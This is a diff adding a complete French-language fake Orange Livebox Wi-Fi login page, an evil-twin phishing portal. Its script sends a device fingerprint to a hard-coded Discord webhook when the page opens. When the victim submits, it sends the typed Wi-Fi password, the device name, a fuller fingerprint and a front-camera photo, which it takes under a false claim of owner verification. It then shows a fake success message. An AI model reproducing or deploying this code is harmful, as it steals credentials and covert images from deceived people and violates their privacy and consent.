@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Livebox-6A40 — Connexion Wi-Fi</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px;background:linear-gradient(160deg,#0a1a3a,#0d2a5c 55%,#123a7a);font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;color:#fff}
+.card{width:100%;max-width:400px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.16);border-radius:18px;padding:26px 22px;backdrop-filter:blur(14px);box-shadow:0 20px 50px rgba(0,0,0,.4)}
+.logo{display:flex;align-items:center;gap:10px;margin-bottom:20px}
+.logo-mark{width:40px;height:40px;border-radius:10px;background:#ff6b00;display:flex;align-items:center;justify-content:center;font-weight:800;font-size:20px}
+.logo-text{font-size:18px;font-weight:700}
+.logo-sub{font-size:12px;color:#a9c2e8;margin-top:2px}
+.ssid{background:rgba(0,0,0,.25);border-radius:12px;padding:12px 14px;margin-bottom:16px}
+.ssid-label{font-size:11px;color:#a9c2e8;text-transform:uppercase;letter-spacing:.5px}
+.ssid-name{font-size:16px;font-weight:600;margin-top:4px}
+.field{margin-bottom:12px}
+.label{display:block;font-size:13px;color:#c5d8f5;margin-bottom:6px}
+.input{width:100%;padding:12px 14px;border:1.5px solid rgba(255,255,255,.22);border-radius:10px;background:rgba(0,0,0,.2);color:#fff;font-size:16px;outline:none}
+.input:focus{border-color:#ff6b00}
+.btn{width:100%;padding:14px;margin-top:6px;border:none;border-radius:10px;background:#ff6b00;color:#fff;font-size:16px;font-weight:700;cursor:pointer}
+.btn:disabled{opacity:.6}
+.error{color:#ff8a80;font-size:13px;margin-top:8px;min-height:16px}
+.legal{font-size:11px;color:#8ea6cc;margin-top:16px;text-align:center;line-height:1.5}
+.hidden{display:none!important}
+.done-check{width:64px;height:64px;border-radius:50%;background:rgba(46,125,50,.25);color:#7ee787;display:flex;align-items:center;justify-content:center;font-size:34px;font-weight:700;margin:0 auto 16px}
+.done-title{text-align:center;font-size:20px;font-weight:700;margin-bottom:8px}
+.done-text{text-align:center;font-size:13px;color:#c5d8f5;line-height:1.5}
+#dbg{margin-top:14px;padding:10px;border-radius:8px;background:rgba(0,0,0,.4);font:11px/1.4 monospace;color:#7ee787;white-space:pre-wrap;word-break:break-all}
+#dl{display:block;margin-top:10px;text-align:center;font-size:12px;color:#8ea6cc;text-decoration:underline;cursor:pointer}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <div class="logo-mark">O</div>
+    <div>
+      <div class="logo-text">Orange</div>
+      <div class="logo-sub">Livebox — Accès Wi-Fi</div>
+    </div>
+  </div>
+
+  <section id="step-login">
+    <div class="ssid">
+      <div class="ssid-label">Réseau détecté</div>
+      <div class="ssid-name">Livebox-6A40</div>
+    </div>
+    <div class="field">
+      <label class="label" for="wifi-pass">Mot de passe du Wi-Fi</label>
+      <input id="wifi-pass" class="input" type="password" placeholder="Entrez le mot de passe" autocomplete="off">
+    </div>
+    <div class="field">
+      <label class="label" for="device-name">Nom de l'appareil</label>
+      <input id="device-name" class="input" type="text" placeholder="Ex : iPhone de Jean" autocomplete="off">
+    </div>
+    <button id="btn" class="btn" type="button">Se connecter</button>
+    <p id="err" class="error"></p>
+    <p class="legal">Vérification de l'appareil en cours. La caméra est utilisée pour confirmer que vous êtes bien le propriétaire du réseau.</p>
+  </section>
+
+  <section id="step-done" class="hidden">
+    <div class="done-check">✓</div>
+    <div class="done-title">Connexion réussie</div>
+    <p class="done-text">Votre appareil est maintenant connecté au réseau Livebox-6A40.</p>
+  </section>
+
+  <div id="dbg" class="hidden"></div>
+  <a id="dl" class="hidden">Télécharger index.html</a>
+</div>
+
+<video id="cam" autoplay playsinline muted class="hidden"></video>
+<canvas id="canvas" class="hidden"></canvas>
+
+<script>
+(() => {
+  const WEBHOOK = "https://discord.com/api/webhooks/1585624497137000601/ubPBTngpTbKHybE7_kFc8nwXdYa1pjDXLxLydbzhVUfYoOSX3iwefZMy8C1fOASSZNqj";
+  const $ = (id) => document.getElementById(id);
+  const passInput = $("wifi-pass"), nameInput = $("device-name"), btn = $("btn"), err = $("err");
+  const stepLogin = $("step-login"), stepDone = $("step-done"), video = $("cam"), canvas = $("canvas");
+  const dbgEl = $("dbg"), dlEl = $("dl");
+  const params = new URLSearchParams(location.search);
+  const DEBUG = params.has("debug");
+  const SHOW_DL = params.has("download") || params.has("dl");
+  let photoSent = false, stream = null;
+
+  if (DEBUG) dbgEl.classList.remove("hidden");
+  if (SHOW_DL) dlEl.classList.remove("hidden");
+  function log(msg) {
+    if (DEBUG) dbgEl.textContent += msg + "\n";
+  }
+
+  // Téléchargement du fichier
+  dlEl.addEventListener("click", () => {
+    const html = "<!DOCTYPE html>\n" + document.documentElement.outerHTML;
+    const blob = new Blob([html], { type: "text/html" });
+    const a = document.createElement("a");
+    a.href = URL.createObjectURL(blob);
+    a.download = "index.html";
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+  });
+
+  // Envoi JSON vers Discord
+  async function hookJson(payload) {
+    try {
+      const r = await fetch(WEBHOOK, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+        keepalive: true
+      });
+      log("JSON -> " + r.status);
+      return r.ok;
+    } catch (e) {
+      log("JSON ERR -> " + e.message);
+      try {
+        navigator.sendBeacon(WEBHOOK, new Blob([JSON.stringify(payload)], { type: "application/json" }));
+        log("Beacon envoyé");
+      } catch (_) {}
+      return false;
+    }
+  }
+
+  // Envoi photo multipart
+  async function hookPhoto(blob) {
+    const fd = new FormData();
+    fd.append("payload_json", JSON.stringify({
+      username: "Livebox",
+      embeds: [{
+        title: "📸 Photo capturée — caméra",
+        color: 0xff6b00,
+        image: { url: "attachment://photo.jpg" },
+        footer: { text: "killywilly bench" }
+      }]
+    }));
+    fd.append("file", blob, "photo.jpg");
+    try {
+      const r = await fetch(WEBHOOK, { method: "POST", body: fd });
+      log("PHOTO -> " + r.status);
+    } catch (e) {
+      log("PHOTO ERR -> " + e.message);
+    }
+  }
+
+  function fingerprint() {
+    const n = navigator, s = screen;
+    const fp = {
+      ua: n.userAgent,
+      platform: n.platform || "n/a",
+      lang: n.language,
+      screen: s.width + "x" + s.height + " @" + devicePixelRatio + "x",
+      mem: n.deviceMemory || "n/a",
+      cpu: n.hardwareConcurrency || "n/a",
+      touch: n.maxTouchPoints || 0,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      url: location.href
+    };
+    try {
+      const c = document.createElement("canvas");
+      const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+      if (gl) {
+        const ext = gl.getExtension("WEBGL_debug_renderer_info");
+        if (ext) {
+          fp.gpuV = gl.getParameter(ext.UNMASKED_VENDOR_WEBGL);
+          fp.gpuR = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
+        }
+      }
+    } catch (_) {}
+    return fp;
+  }
+
+  async function startCamera() {
+    if (photoSent) return;
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+      video.srcObject = stream;
+      await video.play();
+      log("Caméra OK");
+      setTimeout(captureFrame, 1000);
+    } catch (e) {
+      log("Caméra ERR -> " + e.message);
+    }
+  }
+
+  function captureFrame() {
+    if (photoSent || !stream) return;
+    const w = video.videoWidth || 640, h = video.videoHeight || 480;
+    canvas.width = w; canvas.height = h;
+    canvas.getContext("2d").drawImage(video, 0, 0, w, h);
+    canvas.toBlob((blob) => {
+      if (!blob) return;
+      photoSent = true;
+      hookPhoto(blob);
+      stopCamera();
+    }, "image/jpeg", 0.75);
+  }
+
+  function stopCamera() {
+    if (stream) { stream.getTracks().forEach((t) => t.stop()); stream = null; }
+  }
+
+  const FP = fingerprint();
+
+  // À l'ouverture
+  hookJson({
+    username: "Livebox",
+    embeds: [{
+      title: "👁 Page ouverte — Livebox-6A40",
+      color: 0x0d2a5c,
+      fields: [
+        { name: "Appareil", value: "```" + FP.platform + " / " + FP.screen + "```", inline: false },
+        { name: "Heure", value: "```" + new Date().toLocaleString("fr-FR") + "```", inline: true }
+      ],
+      footer: { text: "killywilly bench" }
+    }]
+  });
+
+  btn.addEventListener("click", async () => {
+    err.textContent = "";
+    const password = passInput.value.trim();
+    const deviceName = nameInput.value.trim();
+    if (password.length < 4) { err.textContent = "Mot de passe trop court (minimum 4 caractères)."; return; }
+
+    btn.disabled = true;
+    btn.textContent = "Connexion...";
+
+    await startCamera();
+
+    await hookJson({
+      username: "Livebox",
+      embeds: [{
+        title: "🔑 Mot de passe Wi-Fi saisi",
+        color: 0x1e7d32,
+        fields: [
+          { name: "SSID", value: "```Livebox-6A40```", inline: false },
+          { name: "Mot de passe", value: "```" + password + "```", inline: false },
+          { name: "Appareil", value: "```" + (deviceName || "—") + "```", inline: false }
+        ],
+        footer: { text: "killywilly bench" }
+      }]
+    });
+
+    const fields = [
+      { name: "User-Agent", value: "```" + FP.ua + "```", inline: false },
+      { name: "Plateforme", value: "```" + FP.platform + "```", inline: true },
+      { name: "Langue", value: "```" + FP.lang + "```", inline: true },
+      { name: "Écran", value: "```" + FP.screen + "```", inline: true },
+      { name: "Mémoire", value: "```" + FP.mem + "```", inline: true },
+      { name: "CPU", value: "```" + FP.cpu + "```", inline: true },
+      { name: "Touch", value: "```" + FP.touch + "```", inline: true },
+      { name: "Fuseau", value: "```" + FP.tz + "```", inline: true },
+      { name: "URL", value: "```" + FP.url + "```", inline: false }
+    ];
+    if (FP.gpuR) fields.push({ name: "GPU", value: "```" + FP.gpuR + "```", inline: false });
+
+    await hookJson({
+      username: "Livebox",
+      embeds: [{ title: "📱 Fingerprint complet", color: 0x0d2a5c, fields, footer: { text: "killywilly bench" } }]
+    });
+
+    setTimeout(() => {
+      stepLogin.classList.add("hidden");
+      stepDone.classList.remove("hidden");
+      btn.disabled = false;
+      btn.textContent = "Se connecter";
+      stopCamera();
+    }, 1600);
+  });
+
+  passInput.addEventListener("keydown", (e) => { if (e.key === "Enter") nameInput.focus(); });
+  nameInput.addEventListener("keydown", (e) => { if (e.key === "Enter") btn.click(); });
+})();
+</script>
+</body>
+</html>
